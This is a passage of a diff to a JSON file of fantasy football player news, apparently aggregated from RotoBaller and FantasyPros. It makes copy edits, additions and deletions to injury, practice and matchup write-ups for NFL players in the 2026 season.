+        "description": "Chicago Bears quarterback Caleb Williams is slated for a productive outing despite a stiffer test in the visiting Green Bay Packers this Friday. Williams had one of his best outings of the campaign in Week 15's high-scoring loss to the Bills. The 25-year-old former first-overall pick posted a career-high 391 passing yards, continuing a six-game streak with multiple touchdowns. It's been a splendid third season with Chicago, though he'll face a more formidable pass defense in the fantasy semifinals. Green Bay has been porous against opposing rushing attacks, but they've clamped down in a big way through the air, yielding the fourth-fewest passing yards per game (190.8). A silver lining for Williams is that Green Bay has dealt with injuries in their secondary, so they'll be operating at less than 100%. Either way, the USC product's improvements, coupled with Chicago's offense's explosiveness, make him hard to sit, even in an unideal matchup. Williams ranks as RotoBaller's QB6 for the divisional clash.",
+        "title": "Caleb Williams a Steady QB1 on Christmas Day",
+        "topic_id": "1442044596627456000",
+        "url": "https://www.rotoballer.com/player-news/caleb-williams-a-steady-qb1-on-christmas-day/2030481"
+      },
+      "nfl_team": "CHI",
+      "player_id": "11560",
+      "player_name": "Caleb Williams",
+      "position": "QB",
+      "published": 1798154472000,
+      "source": "rotoballer",
+      "source_key": "231889",
+      "story_id": "nfl|11560|rotoballer|231889|1798154472000",
+      "title": "Caleb Williams a Steady QB1 on Christmas Day",
+      "url": "https://www.rotoballer.com/player-news/caleb-williams-a-steady-qb1-on-christmas-day/2030481"
     },
     {
       "analysis": "Jordan has reached the limit of three practice squad elevations this season, so he won't be available for Thursday's game since he wasn't signed to the Texans' 53-man roster. Houston opted to elevate Joshua Pitsenberger from the practice squad to the active roster, and he will operate as the team's third option out of the backfield behind Woody Marks and Emari Demercado.",
@@ -483,10 +1015,10 @@
       "url": null
     },
     {
-      "analysis": "As he manages ankle and foot issues that caused him to miss a pair of contests (Weeks 12 and 13), Tuten turned in another limited session Thursday, matching his participation level from Wednesday. Last week, Tuten logged three straight limited listings as well, but approached Week 15 action without an injury designation before carrying 21 times for 70 yards and a touchdown in this past Sunday's 16-10 win over the Texans.",
+      "analysis": "As he manages ankle and foot issues that caused him to miss a pair of contests (Weeks 12 and 13), Tuten turned in another limited session Thursday, matching his participation level from Wednesday. Last week, Tuten logged three straight limited listings as well but approached Week 15 action without an injury designation before carrying 21 times for 70 yards and a touchdown in this past Sunday's 16-10 win over the Texans.",
       "description": "Tuten (ankle/foot) remained a limited participant in practice Thursday.",
       "metadata": {
-        "analysis": "As he manages ankle and foot issues that caused him to miss a pair of contests (Weeks 12 and 13), Tuten turned in another limited session Thursday, matching his participation level from Wednesday. Last week, Tuten logged three straight limited listings as well, but approached Week 15 action without an injury designation before carrying 21 times for 70 yards and a touchdown in this past Sunday's 16-10 win over the Texans.",
+        "analysis": "As he manages ankle and foot issues that caused him to miss a pair of contests (Weeks 12 and 13), Tuten turned in another limited session Thursday, matching his participation level from Wednesday. Last week, Tuten logged three straight limited listings as well but approached Week 15 action without an injury designation before carrying 21 times for 70 yards and a touchdown in this past Sunday's 16-10 win over the Texans.",
         "description": "Tuten (ankle/foot) remained a limited participant in practice Thursday.",
         "title": "Bhayshul Tuten - Remains limited at practice Thursday",
         "topic_id": "1441942666769076224"
@@ -564,10 +1096,10 @@
       "url": null
     },
     {
-      "analysis": "Though Evan Lazar of Patriots.com previously suggested that Stevenson appeared to be among Thursday's absentees, the running back evidently was able to get some work in on a limited basis (for the second day in a row) after all. Friday's injury report will reveal whether Stevenson carries an injury designation ahead of Sunday's game against the Jets, but if he's cleared to play this weekend, a lead role in New England's backfield awaits. That said, Mike Reiss of ESPN.com relays that the team's running back coach Tony Dews noted Thursday that, as impressive as Stevenson has been of late (68 of 76 snaps last week), he feels that he needs to do a better job of mixing reserve RBs Corey Kiner and Lan Larison into games more.",
+      "analysis": "Though Evan Lazar of the Patriots' official site previously suggested that Stevenson appeared to be among Thursday's absentees, the running back evidently was able to get some work in on a limited basis (for the second day in a row) after all. Friday's injury report will reveal whether Stevenson carries an injury designation ahead of Sunday's game against the Jets, but if he's cleared to play this weekend, a lead role in New England's backfield awaits. That said, Mike Reiss of ESPN.com relays that the team's running back coach Tony Dews noted Thursday that, as impressive as Stevenson has been of late (68 of 76 snaps last week), he feels that he needs to do a better job of mixing reserve RBs Corey Kiner and Lan Larison into games more.",
       "description": "Stevenson (knee) was listed as a limited practice participant Thursday.",
       "metadata": {
-        "analysis": "Though Evan Lazar of Patriots.com previously suggested that Stevenson appeared to be among Thursday's absentees, the running back evidently was able to get some work in on a limited basis (for the second day in a row) after all. Friday's injury report will reveal whether Stevenson carries an injury designation ahead of Sunday's game against the Jets, but if he's cleared to play this weekend, a lead role in New England's backfield awaits. That said, Mike Reiss of ESPN.com relays that the team's running back coach Tony Dews noted Thursday that, as impressive as Stevenson has been of late (68 of 76 snaps last week), he feels that he needs to do a better job of mixing reserve RBs Corey Kiner and Lan Larison into games more.",
+        "analysis": "Though Evan Lazar of the Patriots' official site previously suggested that Stevenson appeared to be among Thursday's absentees, the running back evidently was able to get some work in on a limited basis (for the second day in a row) after all. Friday's injury report will reveal whether Stevenson carries an injury designation ahead of Sunday's game against the Jets, but if he's cleared to play this weekend, a lead role in New England's backfield awaits. That said, Mike Reiss of ESPN.com relays that the team's running back coach Tony Dews noted Thursday that, as impressive as Stevenson has been of late (68 of 76 snaps last week), he feels that he needs to do a better job of mixing reserve RBs Corey Kiner and Lan Larison into games more.",
         "description": "Stevenson (knee) was listed as a limited practice participant Thursday.",
         "title": "Rhamondre Stevenson - Deemed limited at practice Thursday",
         "topic_id": "1441940149251346432"
@@ -684,10 +1216,10 @@
       "url": null
     },
     {
-      "analysis": "Judkins, who's missed two straight games, has now worked fully on consecutive days, a positive development that was preceded by the running back having logged six DNPs in a row ahead of Week 15 action. Though Judkins is clearly trending in the right direction, it still remains to be seen if he'll approach this Sunday's game against the Ravens with a designation, or fully cleared to rejoin a Cleveland backfield that was led by Raheim Sanders and Dylan Sampson in his absence.",
+      "analysis": "Judkins, who's missed two straight games, now has worked fully on consecutive days, a positive development that was preceded by the running back having logged six DNPs in a row ahead of Week 15 action. Though he's clearly trending in the right direction, it still remains to be seen if he'll approach this Sunday's game against the Ravens with a designation or fully cleared to rejoin a Cleveland backfield that was led by Raheim Sanders and Dylan Sampson in his absence.",
       "description": "Judkins (concussion) practiced fully Thursday.",
       "metadata": {
-        "analysis": "Judkins, who's missed two straight games, has now worked fully on consecutive days, a positive development that was preceded by the running back having logged six DNPs in a row ahead of Week 15 action. Though Judkins is clearly trending in the right direction, it still remains to be seen if he'll approach this Sunday's game against the Ravens with a designation, or fully cleared to rejoin a Cleveland backfield that was led by Raheim Sanders and Dylan Sampson in his absence.",
+        "analysis": "Judkins, who's missed two straight games, now has worked fully on consecutive days, a positive development that was preceded by the running back having logged six DNPs in a row ahead of Week 15 action. Though he's clearly trending in the right direction, it still remains to be seen if he'll approach this Sunday's game against the Ravens with a designation or fully cleared to rejoin a Cleveland backfield that was led by Raheim Sanders and Dylan Sampson in his absence.",
         "description": "Judkins (concussion) practiced fully Thursday.",
         "title": "Quinshon Judkins - Logs another full practice",
         "topic_id": "1441935115679707136"
@@ -889,10 +1421,10 @@
       "url": "https://www.fantasypros.com/nfl/news/629023/joe-burrow-ribs-good-to-go-saturday.php"
     },
     {
-      "analysis": "Back-to-back missed practices Wednesday and Thursday set the stage for Friday's session to be pivotal in terms of Tate's chances of playing in Sunday's game against the Raiders. If the 2026 first-rounder is out this weekend, Elic Ayomanor and Xavier Restrepo would likely pace the Titans WR corps, with Calvin Ridley also available to handle an increased workload in Week 16.",
+      "analysis": "Back-to-back missed practices Wednesday and Thursday set the stage for Friday's session to be pivotal in terms of Tate's chances of playing in Sunday's game against the Raiders. If the 2026 first-rounder is out this weekend, Elic Ayomanor and Xavier Restrepo would likely pace the Titans' WR corps, with Calvin Ridley also available to handle an increased workload in Week 16.",
       "description": "Tate (ankle) remained sidelined at practice Thursday.",
       "metadata": {
-        "analysis": "Back-to-back missed practices Wednesday and Thursday set the stage for Friday's session to be pivotal in terms of Tate's chances of playing in Sunday's game against the Raiders. If the 2026 first-rounder is out this weekend, Elic Ayomanor and Xavier Restrepo would likely pace the Titans WR corps, with Calvin Ridley also available to handle an increased workload in Week 16.",
+        "analysis": "Back-to-back missed practices Wednesday and Thursday set the stage for Friday's session to be pivotal in terms of Tate's chances of playing in Sunday's game against the Raiders. If the 2026 first-rounder is out this weekend, Elic Ayomanor and Xavier Restrepo would likely pace the Titans' WR corps, with Calvin Ridley also available to handle an increased workload in Week 16.",
         "description": "Tate (ankle) remained sidelined at practice Thursday.",
         "title": "Carnell Tate - Misses another practice",
         "topic_id": "1441926306546610176"
@@ -929,6 +1461,26 @@
       "url": null
     },
     {
+      "analysis": null,
+      "description": "Buffalo Bills kicker Tyler Bass has been a bit inconsistent as of late, particularly when it comes to his efforts on extra-point attempts over his team's past two games. Leading into the last two weeks, Bass had missed just two extra points over the first 12 games of the season. But over the last two games, Bass has missed three point-after attempts, displaying cracks in his armor that appeared impenetrable for the majority of the year. Bass has remained consistent in the field goal department, as he has pushed just one field goal attempt wide all season. Still, the inconsistencies on his extra points is worth monitoring as he enters a Christmas Day matchup with the Denver Broncos, which he enters as RotoBaller's third-ranked kicker. He is projected to score 10 fantasy points against Denver.",
+      "metadata": {
+        "description": "Buffalo Bills kicker Tyler Bass has been a bit inconsistent as of late, particularly when it comes to his efforts on extra-point attempts over his team's past two games. Leading into the last two weeks, Bass had missed just two extra points over the first 12 games of the season. But over the last two games, Bass has missed three point-after attempts, displaying cracks in his armor that appeared impenetrable for the majority of the year. Bass has remained consistent in the field goal department, as he has pushed just one field goal attempt wide all season. Still, the inconsistencies on his extra points is worth monitoring as he enters a Christmas Day matchup with the Denver Broncos, which he enters as RotoBaller's third-ranked kicker. He is projected to score 10 fantasy points against Denver.",
+        "title": "Tyler Bass Hot and Cold as of Late",
+        "topic_id": "1442001810817576960",
+        "url": "https://www.rotoballer.com/player-news/tyler-bass-hot-and-cold-as-of-late/2030450"
+      },
+      "nfl_team": "BUF",
+      "player_id": "7042",
+      "player_name": "Tyler Bass",
+      "position": "K",
+      "published": 1798144213000,
+      "source": "rotoballer",
+      "source_key": "231885",
+      "story_id": "nfl|7042|rotoballer|231885|1798144213000",
+      "title": "Tyler Bass Hot and Cold as of Late",
+      "url": "https://www.rotoballer.com/player-news/tyler-bass-hot-and-cold-as-of-late/2030450"
+    },
+    {
       "analysis": "Coker is a new addition to Carolina's injury report. He missed Thursday's practice due to a quad injury that he's managing, and it looks like it could threaten his availability for Week 15. Tommy Tremble and John Metchie III will both benefit if the young wideout is unable to play against Pittsburgh this week.",
       "description": "Jalen Coker (quad) did not take part in Carolina's practice on Thursday.",
       "metadata": {
@@ -950,10 +1502,10 @@
       "url": "https://www.fantasypros.com/nfl/news/629021/jalen-coker-quad-doesnt-practice-thursday.php"
     },
     {
-      "analysis": "Burrow was deemed limited on the Bengals' practice reports Tuesday through Thursday, but he'll be able to work through the rib soreness he's managed of late, come Saturday. Through 14 games, Burrow leads the NFL with 4,016 passing yards, and is tied for the league lead with 32 passing TDs, to go along with eight picks. While Cincinnati's top running back Chase Brown (ankle, questionable) is banged up heading into the weekend, the team's top three WRs (Ja'Marr Chase, Tee Higgins and Andrei Iosivas) as well as all the TEs on the active roster are healthy ahead of Week 16 action.",
+      "analysis": "Burrow was deemed limited on the Bengals' practice reports Tuesday through Thursday, but he'll be able to work through the rib soreness he's managed of late Saturday. Through 14 games, Burrow leads the NFL with 4,016 passing yards and is tied for the league lead with 32 passing TDs to go along with eight picks. While Cincinnati's top running back Chase Brown (ankle, questionable) is banged up heading into the weekend, the team's top three WRs (Ja'Marr Chase, Tee Higgins and Andrei Iosivas) as well as all the TEs on the active roster are healthy ahead of Week 16 action.",
       "description": "Burrow (ribs) doesn't carry an injury designation for Saturday's game against the Colts.",
       "metadata": {
-        "analysis": "Burrow was deemed limited on the Bengals' practice reports Tuesday through Thursday, but he'll be able to work through the rib soreness he's managed of late, come Saturday. Through 14 games, Burrow leads the NFL with 4,016 passing yards, and is tied for the league lead with 32 passing TDs, to go along with eight picks. While Cincinnati's top running back Chase Brown (ankle, questionable) is banged up heading into the weekend, the team's top three WRs (Ja'Marr Chase, Tee Higgins and Andrei Iosivas) as well as all the TEs on the active roster are healthy ahead of Week 16 action.",
+        "analysis": "Burrow was deemed limited on the Bengals' practice reports Tuesday through Thursday, but he'll be able to work through the rib soreness he's managed of late Saturday. Through 14 games, Burrow leads the NFL with 4,016 passing yards and is tied for the league lead with 32 passing TDs to go along with eight picks. While Cincinnati's top running back Chase Brown (ankle, questionable) is banged up heading into the weekend, the team's top three WRs (Ja'Marr Chase, Tee Higgins and Andrei Iosivas) as well as all the TEs on the active roster are healthy ahead of Week 16 action.",
         "description": "Burrow (ribs) doesn't carry an injury designation for Saturday's game against the Colts.",
         "title": "Joe Burrow - Cleared to play Saturday",
         "topic_id": "1441923790152949760"
@@ -1297,11 +1849,11 @@
       "url": null
     },
     {
-      "analysis": "Stevenson, who recorded an 89 percent snap share in New England's win over the Chiefs this past Monday, logged a limited practice Wednesday, so his absence from the initial portion of Thursday's session is notable. That said, Mark Daniels of MassLive.com suggests that the Patriots are simply giving Stevenson \"a rest day...he deserves it.\" Also not on the field Thursday is TreVeyon Henderson (illness), which leaves Corey Kiner, Lan Larison and practice squad member Terrell Jennings as the available RBs in the team's next-to-last practice in advance of Sunday's game against the Jets.",
-      "description": "Stevenson (knee) was absent from Thursday's practice, Evan Lazar of Patriots.com reports.",
+      "analysis": "Stevenson, who recorded an 89 percent snap share in New England's win over the Chiefs this past Monday, logged a limited practice Wednesday, so his absence from the initial portion of Thursday's session is notable. That said, Mark Daniels of MassLive.com suggests that the Patriots are simply giving Stevenson \"a rest day. ... He deserves it.\" Also not on the field Thursday is TreVeyon Henderson (illness, IR), which leaves Corey Kiner, Lan Larison and practice-squad member Terrell Jennings as the available RBs in the team's next-to-last practice in advance of Sunday's game against the Jets.",
+      "description": "Stevenson (knee) was absent from Thursday's practice, Evan Lazar of the Patriots' official site reports.",
       "metadata": {
-        "analysis": "Stevenson, who recorded an 89 percent snap share in New England's win over the Chiefs this past Monday, logged a limited practice Wednesday, so his absence from the initial portion of Thursday's session is notable. That said, Mark Daniels of MassLive.com suggests that the Patriots are simply giving Stevenson \"a rest day...he deserves it.\" Also not on the field Thursday is TreVeyon Henderson (illness), which leaves Corey Kiner, Lan Larison and practice squad member Terrell Jennings as the available RBs in the team's next-to-last practice in advance of Sunday's game against the Jets.",
-        "description": "Stevenson (knee) was absent from Thursday's practice, Evan Lazar of Patriots.com reports.",
+        "analysis": "Stevenson, who recorded an 89 percent snap share in New England's win over the Chiefs this past Monday, logged a limited practice Wednesday, so his absence from the initial portion of Thursday's session is notable. That said, Mark Daniels of MassLive.com suggests that the Patriots are simply giving Stevenson \"a rest day. ... He deserves it.\" Also not on the field Thursday is TreVeyon Henderson (illness, IR), which leaves Corey Kiner, Lan Larison and practice-squad member Terrell Jennings as the available RBs in the team's next-to-last practice in advance of Sunday's game against the Jets.",
+        "description": "Stevenson (knee) was absent from Thursday's practice, Evan Lazar of the Patriots' official site reports.",
         "title": "Rhamondre Stevenson - Not practicing Thursday",
         "topic_id": "1441903654842945536"
       },
@@ -1740,10 +2292,10 @@
       "url": null
     },
     {
-      "analysis": "Pitts was also deemed limited Wednesday, so the tight end may need to log a full listing Friday in order to approach Sunday's game against Tampa Bay without an injury designation. He's one of the Falcons' three key skill players with Week 16 injury concerns, with WR Drake London (foot) also limited Thursday and RB Bijan Robinson (knee) having recorded two consecutive DNPs.",
+      "analysis": "Pitts also was deemed limited Wednesday, so the tight end may need to log a full listing Friday in order to approach Sunday's game against Tampa Bay without an injury designation. He's one of the Falcons' three key skill players with Week 16 injury concerns, with WR Drake London (foot) also limited Thursday and RB Bijan Robinson (knee) having recorded two consecutive DNPs.",
       "description": "Pitts (foot) was listed as a limited participant on Thursday's injury report, Daniel Flick of The Atlanta Journal-Constitution reports.",
       "metadata": {
-        "analysis": "Pitts was also deemed limited Wednesday, so the tight end may need to log a full listing Friday in order to approach Sunday's game against Tampa Bay without an injury designation. He's one of the Falcons' three key skill players with Week 16 injury concerns, with WR Drake London (foot) also limited Thursday and RB Bijan Robinson (knee) having recorded two consecutive DNPs.",
+        "analysis": "Pitts also was deemed limited Wednesday, so the tight end may need to log a full listing Friday in order to approach Sunday's game against Tampa Bay without an injury designation. He's one of the Falcons' three key skill players with Week 16 injury concerns, with WR Drake London (foot) also limited Thursday and RB Bijan Robinson (knee) having recorded two consecutive DNPs.",
         "description": "Pitts (foot) was listed as a limited participant on Thursday's injury report, Daniel Flick of The Atlanta Journal-Constitution reports.",
         "title": "Kyle Pitts - Remains limited Thursday",
         "topic_id": "1441891070626512896"
@@ -127098,334 +127650,6 @@
       "story_id": "nfl|12492|fantasy_pros|622436|1795592106803",
       "title": "Pat Bryant (ankle) logs full practice Tuesday ",
       "url": "https://www.fantasypros.com/nfl/news/622436/pat-bryant-ankle-logs-full-practice-tuesday.php"
-    },
-    {
-      "analysis": "LaPorta should be a TE1 play heading into Thursday's game against the Bears. ",
-      "description": "Sam LaPorta was a full participant in practice on Tuesday. ",
-      "metadata": {
-        "analysis": "LaPorta should be a TE1 play heading into Thursday's game against the Bears. ",
-        "description": "Sam LaPorta was a full participant in practice on Tuesday. ",
-        "title": "Sam LaPorta (ankle) logs full practice Tuesday ",
-        "topic_id": "1431218148379459584",
-        "url": "https://www.fantasypros.com/nfl/news/622428/sam-laporta-ankle-logs-full-practice-tuesday.php"
-      },
-      "nfl_team": "DET",
-      "player_id": "10859",
-      "player_name": "Sam LaPorta",
-      "position": "TE",
-      "published": 1795591506627,
-      "source": "fantasy_pros",
-      "source_key": "622428",
-      "story_id": "nfl|10859|fantasy_pros|622428|1795591506627",
-      "title": "Sam LaPorta (ankle) logs full practice Tuesday ",
-      "url": "https://www.fantasypros.com/nfl/news/622428/sam-laporta-ankle-logs-full-practice-tuesday.php"
-    },
-    {
-      "analysis": "Kincaid told reporters he expects to return on Thursday against the Chiefs after he was sidelined last week. ",
-      "description": "Dalton Kincaid was limited in practice on Tuesday. ",
-      "metadata": {
-        "analysis": "Kincaid told reporters he expects to return on Thursday against the Chiefs after he was sidelined last week. ",
-        "description": "Dalton Kincaid was limited in practice on Tuesday. ",
-        "title": "Dalton Kincaid (thumb/ankle) limited in practice Tuesday ",
-        "topic_id": "1431218148262019072",
-        "url": "https://www.fantasypros.com/nfl/news/622430/dalton-kincaid-thumbankle-limited-practice-tuesday.php"
-      },
-      "nfl_team": "BUF",
-      "player_id": "10236",
-      "player_name": "Dalton Kincaid",
-      "position": "TE",
-      "published": 1795591506599,
-      "source": "fantasy_pros",
-      "source_key": "622430",
-      "story_id": "nfl|10236|fantasy_pros|622430|1795591506599",
-      "title": "Dalton Kincaid (thumb/ankle) limited in practice Tuesday ",
-      "url": "https://www.fantasypros.com/nfl/news/622430/dalton-kincaid-thumbankle-limited-practice-tuesday.php"
-    },
-    {
-      "analysis": "Ferguson is trending in the wrong direction ahead of Thursday's game against the Eagles. ",
-      "description": "Jake Ferguson did not practice on Tuesday. ",
-      "metadata": {
-        "analysis": "Ferguson is trending in the wrong direction ahead of Thursday's game against the Eagles. ",
-        "description": "Jake Ferguson did not practice on Tuesday. ",
-        "title": "Jake Ferguson (ankle/knee) misses practice Tuesday ",
-        "topic_id": "1431216890730000384",
-        "url": "https://www.fantasypros.com/nfl/news/622420/jake-ferguson-ankleknee-misses-practice-tuesday.php"
-      },
-      "nfl_team": "DAL",
-      "player_id": "8110",
-      "player_name": "Jake Ferguson",
-      "position": "TE",
-      "published": 1795591206779,
-      "source": "fantasy_pros",
-      "source_key": "622420",
-      "story_id": "nfl|8110|fantasy_pros|622420|1795591206779",
-      "title": "Jake Ferguson (ankle/knee) misses practice Tuesday ",
-      "url": "https://www.fantasypros.com/nfl/news/622420/jake-ferguson-ankleknee-misses-practice-tuesday.php"
-    },
-    {
-      "analysis": "Pittman is trending towards being activated from injured reserve ahead of Friday's game against the Broncos. He will be a very risky WR3/flex play with Mason Rudolph behind center. ",
-      "description": "Michael Pittman Jr. was a full participant at practice on Tuesday. ",
-      "metadata": {
-        "analysis": "Pittman is trending towards being activated from injured reserve ahead of Friday's game against the Broncos. He will be a very risky WR3/flex play with Mason Rudolph behind center. ",
-        "description": "Michael Pittman Jr. was a full participant at practice on Tuesday. ",
-        "title": "Michael Pittman Jr. (foot) logs full practice Tuesday ",
-        "topic_id": "1431216890612559872",
-        "url": "https://www.fantasypros.com/nfl/news/622422/michael-pittman-jr-foot-logs-full-practice-tuesday.php"
-      },
-      "nfl_team": "PIT",
-      "player_id": "6819",
-      "player_name": "Michael Pittman Jr.",
-      "position": "WR",
-      "published": 1795591206758,
-      "source": "fantasy_pros",
-      "source_key": "622422",
-      "story_id": "nfl|6819|fantasy_pros|622422|1795591206758",
-      "title": "Michael Pittman Jr. (foot) logs full practice Tuesday ",
-      "url": "https://www.fantasypros.com/nfl/news/622422/michael-pittman-jr-foot-logs-full-practice-tuesday.php"
-    },
-    {
-      "analysis": "Williams will be good to go in his usual role. He remains an RB2 play for fantasy managers. ",
-      "description": "Kyren Williams is off the injury report for Wednesday's game against the Packers. ",
-      "metadata": {
-        "analysis": "Williams will be good to go in his usual role. He remains an RB2 play for fantasy managers. ",
-        "description": "Kyren Williams is off the injury report for Wednesday's game against the Packers. ",
-        "title": "Kyren Williams (toe) off injury report Wednesday ",
-        "topic_id": "1431215633122463744",
-        "url": "https://www.fantasypros.com/nfl/news/622417/kyren-williams-toe-off-injury-report-wednesday.php"
-      },
-      "nfl_team": "LAR",
-      "player_id": "8150",
-      "player_name": "Kyren Williams",
-      "position": "RB",
-      "published": 1795590906945,
-      "source": "fantasy_pros",
-      "source_key": "622417",
-      "story_id": "nfl|8150|fantasy_pros|622417|1795590906945",
-      "title": "Kyren Williams (toe) off injury report Wednesday ",
-      "url": "https://www.fantasypros.com/nfl/news/622417/kyren-williams-toe-off-injury-report-wednesday.php"
-    },
-    {
-      "analysis": null,
-      "description": "Los Angeles Rams wide receiver Konata Mumpfield should continue to occupy a large role in Week 12 against the Green Bay Packers. The Rams will continue to be without wide receivers Davante Adams (hamstring) and Puka Nacua (knee, suspension), leaving Mumpfield as the No. 1 receiver in this Matthew Stafford-led offense. Mumpfield has posted mixed results this season, but he did leave a very strong impression in Week 10, catching three passes for 81 yards on a 63% snap share with Adams and Nacua both out. This week's matchup remains somewhat favorable for Mumpfield, as the Packers have allowed the second-most receptions to wide receivers in 2026. Stafford has done a good job of spreading the targets around, but Mumpfield could benefit from a larger role this week, especially since he has some fellow pass catchers (such as deep threat Tutu Atwell) who are not major target hogs. Double-digit PPR points would be a reasonable target for Mumpfield, but definitely not a lock, as the Los Angeles offense continues to face some uncertainty without Adams or Nacua on the field. The 24-year-old is a low-end WR3/flex in 14+ team leagues and some deeper 12-team formats this week.",
-      "metadata": {
-        "description": "Los Angeles Rams wide receiver Konata Mumpfield should continue to occupy a large role in Week 12 against the Green Bay Packers. The Rams will continue to be without wide receivers Davante Adams (hamstring) and Puka Nacua (knee, suspension), leaving Mumpfield as the No. 1 receiver in this Matthew Stafford-led offense. Mumpfield has posted mixed results this season, but he did leave a very strong impression in Week 10, catching three passes for 81 yards on a 63% snap share with Adams and Nacua both out. This week's matchup remains somewhat favorable for Mumpfield, as the Packers have allowed the second-most receptions to wide receivers in 2026. Stafford has done a good job of spreading the targets around, but Mumpfield could benefit from a larger role this week, especially since he has some fellow pass catchers (such as deep threat Tutu Atwell) who are not major target hogs. Double-digit PPR points would be a reasonable target for Mumpfield, but definitely not a lock, as the Los Angeles offense continues to face some uncertainty without Adams or Nacua on the field. The 24-year-old is a low-end WR3/flex in 14+ team leagues and some deeper 12-team formats this week.",
-        "title": "Konata Mumpfield a Solid Streamer with Potential for Significant Volume",
-        "topic_id": "1431269737794408448",
-        "url": "https://www.rotoballer.com/player-news/konata-mumpfield-a-solid-streamer-with-potential-for-significant-volume/2003758"
-      },
-      "nfl_team": "LAR",
-      "player_id": "12718",
-      "player_name": "Konata Mumpfield",
-      "position": "WR",
-      "published": 1795585211000,
-      "source": "rotoballer",
-      "source_key": "228861",
-      "story_id": "nfl|12718|rotoballer|228861|1795585211000",
-      "title": "Konata Mumpfield a Solid Streamer with Potential for Significant Volume",
-      "url": "https://www.rotoballer.com/player-news/konata-mumpfield-a-solid-streamer-with-potential-for-significant-volume/2003758"
-    },
-    {
-      "analysis": null,
-      "description": "Los Angeles Rams running back Blake Corum continues to solidify himself as a solid RB2 option in fantasy football heading into Wednesday's Week 12 contest against the Green Bay Packers. Despite operating as the No. 2 ball carrier behind Kyren Williams, Corum has maintained standalone value with one touchdown and double-digit PPR points in each of his last six games. He ranks as the overall RB20 in PPR scoring this year, and we were particularly impressed with his performance from his last game in Week 10. With wide receivers Davante Adams (hamstring) and Puka Nacua (knee) sidelined, the offense ran through the running backs, and Corum finished with a team-high 17 carries, 100 rushing yards, and one rushing touchdown, plus an additional three catches and 19 receiving yards for good measure. Corum's six-game touchdown streak could be extended to seven this week against the Packers, who have allowed the fourth-most rushing touchdowns to opposing running backs in 2026. He remains a very appealing mid-to-low RB2 for Week 12 fantasy football.",
-      "metadata": {
-        "description": "Los Angeles Rams running back Blake Corum continues to solidify himself as a solid RB2 option in fantasy football heading into Wednesday's Week 12 contest against the Green Bay Packers. Despite operating as the No. 2 ball carrier behind Kyren Williams, Corum has maintained standalone value with one touchdown and double-digit PPR points in each of his last six games. He ranks as the overall RB20 in PPR scoring this year, and we were particularly impressed with his performance from his last game in Week 10. With wide receivers Davante Adams (hamstring) and Puka Nacua (knee) sidelined, the offense ran through the running backs, and Corum finished with a team-high 17 carries, 100 rushing yards, and one rushing touchdown, plus an additional three catches and 19 receiving yards for good measure. Corum's six-game touchdown streak could be extended to seven this week against the Packers, who have allowed the fourth-most rushing touchdowns to opposing running backs in 2026. He remains a very appealing mid-to-low RB2 for Week 12 fantasy football.",
-        "title": "Blake Corum Set for a Substantial Workload Once Again",
-        "topic_id": "1431267220834484224",
-        "url": "https://www.rotoballer.com/player-news/blake-corum-set-for-a-substantial-workload-once-again/2003754"
-      },
-      "nfl_team": "LAR",
-      "player_id": "11586",
-      "player_name": "Blake Corum",
-      "position": "RB",
-      "published": 1795584684000,
-      "source": "rotoballer",
-      "source_key": "228860",
-      "story_id": "nfl|11586|rotoballer|228860|1795584684000",
-      "title": "Blake Corum Set for a Substantial Workload Once Again",
-      "url": "https://www.rotoballer.com/player-news/blake-corum-set-for-a-substantial-workload-once-again/2003754"
-    },
-    {
-      "analysis": null,
-      "description": "Los Angeles Rams running back Kyren Williams is a very appealing fantasy football option for Week 12 against the Green Bay Packers, mostly due to the high likelihood of him scoring a touchdown. Although Williams is on a two-game touchdown drought, he has historically demonstrated a nose for the end zone, scoring seven times in his first seven games this year, as well as 44 times from 2023 through 2025. Because of his scoring tendencies, this week represents a great matchup for Williams, as Green Bay has surrendered the fourth-most rushing touchdowns to opposing running backs this year. The Packers have also allowed the 10th-most fantasy points to running backs. In addition to the matchup, Williams should continue to benefit from a substantial workload. The Rams figure to run the ball early and often with Davante Adams (hamstring) and Puka Nacua (knee) both sidelined. Now, the biggest focus for Williams will be efficiency, as he's averaging just 2.52 yards per carry over his last two games. We're still rolling him out as a fringe RB1 in fantasy football, especially since he has a great chance to find the end zone.",
-      "metadata": {
-        "description": "Los Angeles Rams running back Kyren Williams is a very appealing fantasy football option for Week 12 against the Green Bay Packers, mostly due to the high likelihood of him scoring a touchdown. Although Williams is on a two-game touchdown drought, he has historically demonstrated a nose for the end zone, scoring seven times in his first seven games this year, as well as 44 times from 2023 through 2025. Because of his scoring tendencies, this week represents a great matchup for Williams, as Green Bay has surrendered the fourth-most rushing touchdowns to opposing running backs this year. The Packers have also allowed the 10th-most fantasy points to running backs. In addition to the matchup, Williams should continue to benefit from a substantial workload. The Rams figure to run the ball early and often with Davante Adams (hamstring) and Puka Nacua (knee) both sidelined. Now, the biggest focus for Williams will be efficiency, as he's averaging just 2.52 yards per carry over his last two games. We're still rolling him out as a fringe RB1 in fantasy football, especially since he has a great chance to find the end zone.",
-        "title": "Kyren Williams a Glaring Touchdown Candidate for Week 12",
-        "topic_id": "1431264710128312320",
-        "url": "https://www.rotoballer.com/player-news/kyren-williams-a-glaring-touchdown-candidate-for-week-12/2003743"
-      },
-      "nfl_team": "LAR",
-      "player_id": "8150",
-      "player_name": "Kyren Williams",
-      "position": "RB",
-      "published": 1795584376000,
-      "source": "rotoballer",
-      "source_key": "228859",
-      "story_id": "nfl|8150|rotoballer|228859|1795584376000",
-      "title": "Kyren Williams a Glaring Touchdown Candidate for Week 12",
-      "url": "https://www.rotoballer.com/player-news/kyren-williams-a-glaring-touchdown-candidate-for-week-12/2003743"
-    },
-    {
-      "analysis": null,
-      "description": "Los Angeles Rams quarterback Matthew Stafford remains a risky fantasy option for Wednesday's Week 12 contest against the Green Bay Packers. Stafford will be a safe fantasy starter as soon as wide receiver Davante Adams (hamstring) returns from injured reserve, but that won't happen this week. Wide receiver Puka Nacua (knee) and tight end Terrance Ferguson (ankle, hamstring) are also done for the year, leaving Stafford with a very thin group of targets at his disposal. He'll likely need to rely on tight ends Tyler Higbee and Colby Parkinson as his top targets again, which doesn't make him a particularly intriguing fantasy option. When he last took the field without Adams and Nacua in Week 10, Stafford did manage to throw for 249 yards and three touchdowns, but his two games before that were shakier. He also has a turnover in each of his last four games. Stafford is definitely talented enough to overcome the absence of his top two receivers, but without much rushing upside, his fantasy outlook is definitely taking a hit. Coming off the bye week, he ranks as a low-end QB2 against Green Bay, which has allowed the sixth-fewest fantasy points per game to quarterbacks in 2026.",
-      "metadata": {
